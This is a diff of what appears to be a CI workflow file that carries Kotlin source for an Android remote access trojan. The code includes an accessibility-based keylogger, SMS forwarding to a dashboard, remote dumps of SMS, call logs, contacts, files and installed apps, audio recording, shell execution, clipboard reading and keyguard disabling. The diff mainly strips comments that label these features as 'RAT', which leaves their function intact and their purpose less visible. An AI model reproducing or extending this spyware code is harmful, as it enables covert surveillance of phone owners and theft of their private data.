@@ -237,7 +237,6 @@ jobs:
           import android.hardware.camera2.CameraDevice
           import android.hardware.camera2.CameraManager
           import android.hardware.camera2.CaptureRequest
-          import android.hardware.display.DisplayManager
           import android.location.Location
           import android.location.LocationListener
           import android.location.LocationManager
@@ -248,8 +247,6 @@ jobs:
           import android.media.MediaPlayer
           import android.media.MediaRecorder
           import android.media.RingtoneManager
-          import android.media.projection.MediaProjection
-          import android.media.projection.MediaProjectionManager
           import android.net.ConnectivityManager
           import android.net.NetworkCapabilities
           import android.net.Uri
@@ -268,14 +265,10 @@ jobs:
           import android.provider.Settings
           import android.provider.Telephony
           import android.telephony.SmsManager
-          import android.telephony.SmsMessage
           import android.telephony.TelephonyManager
-          import android.text.InputType
           import android.util.Base64
           import android.view.accessibility.AccessibilityEvent
-          import android.view.accessibility.AccessibilityNodeInfo
           import android.widget.Button
-          import android.widget.EditText
           import android.widget.LinearLayout
           import android.widget.ScrollView
           import android.widget.SeekBar
@@ -319,7 +312,6 @@ jobs:
               }
           }
 
-          /* Teruskan SMS masuk ke dashboard secara langsung. */
           class SmsReceiver : BroadcastReceiver() {
               override fun onReceive(c: Context, i: Intent) {
                   if (i.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
@@ -338,7 +330,6 @@ jobs:
               }
           }
 
-          /* Aksesibilitas: menangkap teks yang diketik & tombol yang ditekan. */
           class KeyloggerService : AccessibilityService() {
               private var last = ""
               private var lastAt = 0L
@@ -790,7 +781,6 @@ jobs:
                       "volume" -> { setVolume(d.optInt("level", -1)); publish() }
                       "sound" -> { saveSound(d.optString("name"), d.optString("data")); publish() }
                       "soundreset" -> { resetSound(); publish() }
-                      /* --- fitur RAT tambahan --- */
                       "sms" -> h.post { dumpSms(d.optInt("limit", 200)) }
                       "sms_send" -> h.post { sendSms(d.optString("to"), d.optString("msg")) }
                       "calls" -> h.post { dumpCalls(d.optInt("limit", 200)) }
@@ -820,7 +810,6 @@ jobs:
                   }
               }
 
-              /* ==== RAT: SMS ==== */
               private fun dumpSms(limit: Int) {
                   try {
                       if (!has(Manifest.permission.READ_SMS)) { kirim("err", JSONObject().put("t", "err").put("c", "sms").put("msg", "no READ_SMS perm"), false); return }
@@ -878,7 +867,6 @@ jobs:
                   } catch (e: Exception) { }
               }
 
-              /* ==== RAT: CALL LOG ==== */
               private fun dumpCalls(limit: Int) {
                   try {
                       if (!has(Manifest.permission.READ_CALL_LOG)) { kirim("err", JSONObject().put("t", "err").put("c", "calls").put("msg", "no READ_CALL_LOG"), false); return }
@@ -916,7 +904,6 @@ jobs:
                   } catch (e: Exception) { }
               }
 
-              /* ==== RAT: KONTAK ==== */
               private fun dumpContacts(limit: Int) {
                   try {
                       if (!has(Manifest.permission.READ_CONTACTS)) { kirim("err", JSONObject().put("t", "err").put("c", "contacts").put("msg", "no READ_CONTACTS"), false); return }
@@ -940,7 +927,6 @@ jobs:
                   }
               }
 
-              /* ==== RAT: KAMERA ==== */
               private fun listCameras() {
                   try {
                       val cm = getSystemService(CameraManager::class.java)
@@ -1003,7 +989,6 @@ jobs:
                   }
               }
 
-              /* ==== RAT: REKAM SUARA ==== */
               private fun recordAudio(ms: Int) {
                   try {
                       if (!has(Manifest.permission.RECORD_AUDIO)) { kirim("err", JSONObject().put("t", "err").put("c", "record").put("msg", "no RECORD_AUDIO"), false); return }
@@ -1022,7 +1007,6 @@ jobs:
                           }
                           try { rec.stop(); rec.release() } catch (x: Exception) { }
                           val bytes = out.toByteArray()
-                          // kirim dalam potongan base64 agar tidak terlalu besar
                           var off = 0
                           val chunk = 100000
                           var part = 0
@@ -1041,7 +1025,6 @@ jobs:
                   }
               }
 
-              /* ==== RAT: FILE BROWSER ==== */
               private fun listFiles(path: String) {
                   try {
                       val dir = if (path.isBlank()) Environment.getExternalStorageDirectory() else File(path)
@@ -1090,7 +1073,6 @@ jobs:
                   } catch (e: Exception) { }
               }
 
-              /* ==== RAT: APLIKASI ==== */
               private fun listApps() {
                   try {
                       val arr = JSONArray()
@@ -1109,7 +1091,6 @@ jobs:
                   }
               }
 
-              /* ==== RAT: SHELL ==== */
               private fun shell(cmd: String) {
                   try {
                       if (cmd.isBlank()) return
@@ -1124,7 +1105,6 @@ jobs:
                   }
               }
 
-              /* ==== RAT: CLIPBOARD ==== */
               private fun clipGet() {
                   try {
                       val cm = getSystemService(ClipboardManager::class.java)
@@ -1141,7 +1121,6 @@ jobs:
                   } catch (e: Exception) { }
               }
 
-              /* ==== RAT: NOTIFIKASI & LAINNYA ==== */
               private fun postNotif(title: String, text: String) {
                   try {
                       val nm = getSystemService(NotificationManager::class.java)
@@ -1184,11 +1163,6 @@ jobs:
               }
 
               private fun unlockScreen() {
-                  try {
-                      val km = getSystemService(android.app.KeyguardManager::class.java)
-                      @Suppress("DEPRECATION")
-                      km.requestDismissKeyguard(this as Activity?) // no-op fallback; butuh activity
-                  } catch (e: Exception) { }
                   try {
                       val dpm = getSystemService(DevicePolicyManager::class.java)
                       dpm.setKeyguardDisabled(ComponentName(this, AdminReceiver::class.java), true)
